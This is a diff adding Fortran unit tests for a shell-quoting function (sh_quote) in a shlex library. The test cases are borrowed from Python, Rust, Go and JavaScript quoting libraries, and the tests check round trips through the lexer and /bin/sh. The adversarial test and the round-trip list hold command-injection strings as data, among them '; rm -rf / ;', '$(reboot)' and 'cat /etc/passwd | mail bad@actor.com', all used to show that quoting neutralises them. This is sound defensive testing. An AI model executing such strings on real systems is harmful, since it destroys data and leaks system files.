@@ -23,6 +23,9 @@ program shlex_tests
     integer :: nfailed = 0
     integer :: npassed = 0
 
+    ! Number of strings in get_sh_roundtrip_input
+    integer, parameter :: N_SH_ROUNDTRIP = 84
+
     call add_test(test_1())
     call add_test(test_2())
     call add_test(test_3())
@@ -33,7 +36,16 @@ program shlex_tests
     call add_test(test_joined_3())
     call add_test(test_joined_4())
     call add_test(test_quotes_1())
-    
+    call add_test(test_sh_quote_python())
+    call add_test(test_sh_quote_adversarial())
+    call add_test(test_sh_quote_join())
+
+    do ms=1,N_SH_ROUNDTRIP
+        call add_test(test_sh_quote_lexer(ms))
+        call add_test(test_sh_quote_shell(ms))
+        if (nfailed>0) stop 1
+    end do
+
     do ms=1,224
         call add_test(test_mslex(ms,ucrt=.false.))
         if (nfailed>0) stop 1
@@ -280,6 +292,299 @@ program shlex_tests
         end do
 
     end function test_quotes_1
+
+    ! Same length and same characters: unlike ==, trailing spaces count
+    pure logical function same_string(a,b)
+        character(*), intent(in) :: a,b
+        same_string = len(a)==len(b)
+        if (same_string) same_string = a==b
+    end function same_string
+
+    ! sh_quote(input[,force]) gives exactly the expected string
+    logical function sh_quote_is(input,expected,force) result(success)
+        character(*), intent(in) :: input,expected
+        logical, optional, intent(in) :: force
+
+        character(:), allocatable :: quoted
+
+        if (present(force)) then
+            quoted = sh_quote(input,force)
+        else
+            quoted = sh_quote(input)
+        end if
+        success = same_string(quoted,expected)
+        if (.not.success) print "(*(a))", 'sh_quote(',input,') gives [',quoted,'], expected [',expected,']'
+    end function sh_quote_is
+
+    ! Python's sh_quote tests (CPython Lib/test/test_shlex.py: testQuote, testForceQuote)
+    logical function test_sh_quote_python() result(success)
+
+        character(*), parameter :: safe = 'abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789@%_-+=:,./'
+        ! Unsafe characters: "`$\! and three UTF-8 letters (e acute, a grave, sharp s)
+        character(2), parameter :: unsafe(*) = [character(2) :: '"', '`', '$', '\', '!', &
+                                                achar(195)//achar(169), achar(195)//achar(160), achar(195)//achar(159)]
+        integer :: i
+        character(:), allocatable :: u
+
+        success = .true.
+        if (.not.sh_quote_is('', "''")) success = .false.
+        if (.not.sh_quote_is(safe, safe)) success = .false.
+        if (.not.sh_quote_is('test file name', "'test file name'")) success = .false.
+        do i=1,size(unsafe)
+            u = trim(unsafe(i))
+            if (.not.sh_quote_is('test'//u//'name', "'test"//u//"name'")) success = .false.
+            if (.not.sh_quote_is("test"//u//"'name'", "'test"//u//"'""'""'name'""'""''")) success = .false.
+        end do
+
+        if (.not.sh_quote_is('spam', 'spam')) success = .false.
+        if (.not.sh_quote_is('spam', 'spam', force=.false.)) success = .false.
+        if (.not.sh_quote_is('spam', "'spam'", force=.true.)) success = .false.
+        if (.not.sh_quote_is('spam eggs', "'spam eggs'", force=.false.)) success = .false.
+        if (.not.sh_quote_is('spam eggs', "'spam eggs'", force=.true.)) success = .false.
+        if (.not.sh_quote_is("two's-complement", "'two'""'""'s-complement'", force=.false.)) success = .false.
+        if (.not.sh_quote_is('', "''", force=.true.)) success = .false.
+
+    end function test_sh_quote_python
+
+    ! Tests of Go's shellescape.Quote, which is the same algorithm (github.com/alessio/shellescape)
+    logical function test_sh_quote_adversarial() result(success)
+
+        success = .true.
+        if (.not.sh_quote_is('"double quoted"', "'""double quoted""'")) success = .false.
+        if (.not.sh_quote_is("'single quoted'", "''""'""'single quoted'""'""''")) success = .false.
+        if (.not.sh_quote_is('no quotes', "'no quotes'")) success = .false.
+        if (.not.sh_quote_is(';', "';'")) success = .false.
+        if (.not.sh_quote_is('`echo hello`', "'`echo hello`'")) success = .false.
+        if (.not.sh_quote_is(';${}', "';${}'")) success = .false.
+        if (.not.sh_quote_is('foo.example.com', 'foo.example.com')) success = .false.
+        if (.not.sh_quote_is('; rm -rf / ;', "'; rm -rf / ;'")) success = .false.
+        if (.not.sh_quote_is('foo && bar', "'foo && bar'")) success = .false.
+        if (.not.sh_quote_is('foo || bar', "'foo || bar'")) success = .false.
+        if (.not.sh_quote_is('cat /etc/passwd | mail bad@actor.com', "'cat /etc/passwd | mail bad@actor.com'")) &
+            success = .false.
+        if (.not.sh_quote_is('$(reboot)', "'$(reboot)'")) success = .false.
+        if (.not.sh_quote_is('`id`', "'`id`'")) success = .false.
+        if (.not.sh_quote_is('`echo $(whoami)`', "'`echo $(whoami)`'")) success = .false.
+        if (.not.sh_quote_is('$PATH', "'$PATH'")) success = .false.
+        if (.not.sh_quote_is('${HOME}', "'${HOME}'")) success = .false.
+        if (.not.sh_quote_is("'", "''""'""''")) success = .false.
+        if (.not.sh_quote_is("'''", "''""'""''""'""''""'""''")) success = .false.
+        if (.not.sh_quote_is("don't say 'never'", "'don'""'""'t say '""'""'never'""'""''")) success = .false.
+        if (.not.sh_quote_is('"quoted"', "'""quoted""'")) success = .false.
+        if (.not.sh_quote_is("'\""'", "''""'""'\""'""'""''")) success = .false.
+        if (.not.sh_quote_is('foo'//NEWLINE//'bar'//TAB//'baz', "'foo"//NEWLINE//"bar"//TAB//"baz'")) success = .false.
+        if (.not.sh_quote_is('* ? [a-z] {1..10}', "'* ? [a-z] {1..10}'")) success = .false.
+        if (.not.sh_quote_is('> /dev/null 2>&1', "'> /dev/null 2>&1'")) success = .false.
+        if (.not.sh_quote_is('<(ls -la)', "'<(ls -la)'")) success = .false.
+        if (.not.sh_quote_is('C:\Program Files\App\', "'C:\Program Files\App\'")) success = .false.
+
+        ! Shell metacharacters the safe set leaves out
+        if (.not.sh_quote_is('~root', "'~root'")) success = .false.
+        if (.not.sh_quote_is('a#b', "'a#b'")) success = .false.
+        if (.not.sh_quote_is('a^b', "'a^b'")) success = .false.
+        if (.not.sh_quote_is('a!b', "'a!b'")) success = .false.
+        if (.not.sh_quote_is('a*b', "'a*b'")) success = .false.
+
+    end function test_sh_quote_adversarial
+
+    ! Joined quoted words (as Python's shlex.join), and their split back
+    logical function test_sh_quote_join() result(success)
+
+        integer :: i
+        logical :: ok
+        character(:), allocatable :: joined
+        type(shlex_token), allocatable :: tokens(:)
+
+        success = .true.
+
+        ! CPython testJoin
+        if (.not.same_string(sh_quote('a ')//' '//sh_quote('b'), "'a ' b")) success = .false.
+        if (.not.same_string(sh_quote('a')//' '//sh_quote(' b'), "a ' b'")) success = .false.
+        if (.not.same_string(sh_quote('a')//' '//sh_quote(' ')//' '//sh_quote('b'), "a ' ' b")) success = .false.
+        if (.not.same_string(sh_quote('"a')//' '//sh_quote('b"'), "'""a' 'b""'")) success = .false.
+
+        ! Rust shell-words test_join, Go shellescape QuoteCommand
+        if (.not.same_string(sh_quote('a')//' '//sh_quote('b')//' '//sh_quote('c'), 'a b c')) success = .false.
+        if (.not.same_string(sh_quote(' ')//' '//sh_quote('$')//' '//sh_quote(NEWLINE), "' ' '$' '"//NEWLINE//"'")) &
+            success = .false.
+        if (.not.same_string(sh_quote('ls')//' '//sh_quote('-l')//' '//sh_quote('file with space'), &
+                             "ls -l 'file with space'")) success = .false.
+        if (.not.success) then
+            print *, 'sh_quote: joined words differ'
+            return
+        end if
+
+        ! Join every round-trip string and split them back
+        joined = sh_quote(get_sh_roundtrip_input(1))
+        do i=2,N_SH_ROUNDTRIP
+            joined = joined//' '//sh_quote(get_sh_roundtrip_input(i))
+        end do
+        tokens = shlex(joined,ok)
+        success = ok
+        if (success) success = size(tokens)==N_SH_ROUNDTRIP
+        if (.not.success) then
+            print *, 'sh_quote: joined words do not split back into ',N_SH_ROUNDTRIP,' words'
+            return
+        end if
+        do i=1,N_SH_ROUNDTRIP
+            if (.not.same_string(tokens(i)%string,get_sh_roundtrip_input(i))) then
+                print "(a,i0,*(a))", 'sh_quote: joined word ',i,' splits back as [',tokens(i)%string,']'
+                success = .false.
+            end if
+        end do
+
+    end function test_sh_quote_join
+
+    ! The quoted string splits back into the original, as one word
+    logical function test_sh_quote_lexer(id) result(success)
+        integer, intent(in) :: id
+
+        character(:), allocatable :: input,quoted
+        type(shlex_token), allocatable :: tokens(:)
+
+        input  = get_sh_roundtrip_input(id)
+        quoted = sh_quote(input)
+        tokens = shlex(quoted,success)
+        if (success) success = size(tokens)==1
+        if (success) success = same_string(tokens(1)%string,input)
+        if (.not.success) print "(a,i0,*(a))", 'sh_quote round trip ',id,': [',input,'] quoted as [',quoted,'] does not split back'
+
+    end function test_sh_quote_lexer
+
+    ! A POSIX shell reads the quoted string back as the original (skipped without /bin/sh)
+    logical function test_sh_quote_shell(id) result(success)
+        integer, intent(in) :: id
+
+        character(*), parameter :: output_file = 'shlex_sh_quote_test.tmp'
+        character(:), allocatable :: input,output
+        logical :: has_shell
+        integer :: stat,cmdstat,unit,length
+
+        inquire(file='/bin/sh',exist=has_shell)
+        success = .true.
+        if (.not.has_shell) return
+
+        ! execute_command_line runs the command with /bin/sh -c
+        input = get_sh_roundtrip_input(id)
+        call execute_command_line("printf '%s' "//sh_quote(input)//' > '//output_file, &
+                                  exitstat=stat,cmdstat=cmdstat)
+        success = stat==0 .and. cmdstat==0
+        if (success) then
+            open(newunit=unit,file=output_file,access='stream',form='unformatted',status='old',iostat=stat)
+            success = stat==0
+        end if
+        if (success) then
+            inquire(unit=unit,size=length)
+            allocate(character(len=length) :: output)
+            if (length>0) read(unit,iostat=stat) output
+            close(unit,status='delete')
+            success = stat==0 .and. same_string(output,input)
+        end if
+        if (.not.success) print "(a,i0,*(a))", 'sh_quote shell round trip ',id,': [',input,'] quoted as [', &
+                                               sh_quote(input),'] does not come back from /bin/sh'
+
+    end function test_sh_quote_shell
+
+    ! Strings to quote, from the tests of other shell quoting libraries
+    function get_sh_roundtrip_input(id) result(input)
+        integer, intent(in) :: id
+        character(:), allocatable :: input
+
+        select case (id)
+          ! CPython test_shlex.py
+          case (1);  input = 'a '
+          case (2);  input = ' b'
+          case (3);  input = ' '
+          case (4);  input = '"a'
+          case (5);  input = 'b"'
+          case (6);  input = "two's-complement"
+          case (7);  input = 'test file name'
+          case (8);  input = 'test`name'
+          ! Rust shell-words
+          case (9);  input = ''
+          case (10); input = "'"
+          case (11); input = 'abc'
+          case (12); input = 'a '//NEWLINE//'  b'
+          case (13); input = "X'"//NEWLINE//'Y'
+          case (14); input = '~root'
+          case (15); input = '$'
+          case (16); input = NEWLINE
+          case (17); input = ' arg with spaces '
+          case (18); input = "arg ' with "" quotes"
+          case (19); input = 'even newlines are quoted correctly'//NEWLINE
+          case (20); input = NEWLINE//NEWLINE//TAB//' '
+          ! Go go-shellquote
+          case (21); input = "don't you know the dewey decimal system?"
+          case (22); input = '~user'
+          case (23); input = 'u~ser'
+          case (24); input = ' ~user'
+          case (25); input = '!~user'
+          case (26); input = 'foo*'
+          case (27); input = 'M{ovies,usic}'
+          case (28); input = 'ab[cd]'
+          case (29); input = '%3'
+          case (30); input = 'some(parentheses)'
+          case (31); input = '$some_ot~her_)spe!cial_*_characters'
+          case (32); input = "' "
+          ! JavaScript shell-quote
+          case (33); input = "it's a ""neat thing"""
+          case (34); input = '`'
+          case (35); input = 'a'//NEWLINE//'b'
+          case (36); input = ' #(){}*|][!'
+          case (37); input = "'#(){}*|][!"
+          case (38); input = 'X#(){}*|][!'
+          case (39); input = 'a'//NEWLINE//'#'//NEWLINE//'b'
+          case (40); input = '><;{}'
+          case (41); input = 'a\x'
+          case (42); input = 'a"b'
+          case (43); input = '"a"b"'
+          case (44); input = 'a\"b'
+          case (45); input = 'a\b'
+          case (46); input = '~'
+          case (47); input = '~/foo'
+          case (48); input = '~+'
+          case (49); input = '~-'
+          case (50); input = 'x~'
+          case (51); input = 'foo \ bar'
+          case (52); input = 'foo \\ bar'
+          case (53); input = 'foo\'//NEWLINE//'bar'
+          case (54); input = 'CFLAGS=-DRELEASE'
+          case (55); input = 'a@b'
+          case (56); input = 'a^b'
+          case (57); input = 'a,b'
+          case (58); input = 'a!b'
+          case (59); input = "O'Brien!"
+          case (60); input = "'!"
+          case (61); input = "a\'!b"
+          case (62); input = "O'Brien! ""$HOME"" `printf unexpected`;"//NEWLINE//'[*]'
+          ! Go shellescape
+          case (63); input = '; rm -rf / ;'
+          case (64); input = 'foo && bar'
+          case (65); input = 'cat /etc/passwd | mail bad@actor.com'
+          case (66); input = '$(reboot)'
+          case (67); input = '`echo $(whoami)`'
+          case (68); input = '${HOME}'
+          case (69); input = "'''"
+          case (70); input = "don't say 'never'"
+          case (71); input = "'\""'"
+          case (72); input = 'foo'//NEWLINE//'bar'//TAB//'baz'
+          case (73); input = '* ? [a-z] {1..10}'
+          case (74); input = '> /dev/null 2>&1'
+          case (75); input = '<(ls -la)'
+          case (76); input = 'C:\Program Files\App\'
+          case (77); input = 'caf'//achar(195)//achar(169)//' cr'//achar(195)//achar(168)//'me'
+          ! Paths and arguments fpm passes to a shell (fpm#1451)
+          case (78); input = '/Users/John Smith/.local/share/fpm/dependencies'
+          case (79); input = 'my build'
+          case (80); input = '-n'
+          case (81); input = '--'
+          case (82); input = '%s'
+          case (83); input = '\'
+          case (84); input = "it's"//TAB//'$HOME'//CARRIAGE
+          case default
+             error stop 'get_sh_roundtrip_input: no such string'
+        end select
+    end function get_sh_roundtrip_input
 
 
     ! Test case: empty string []
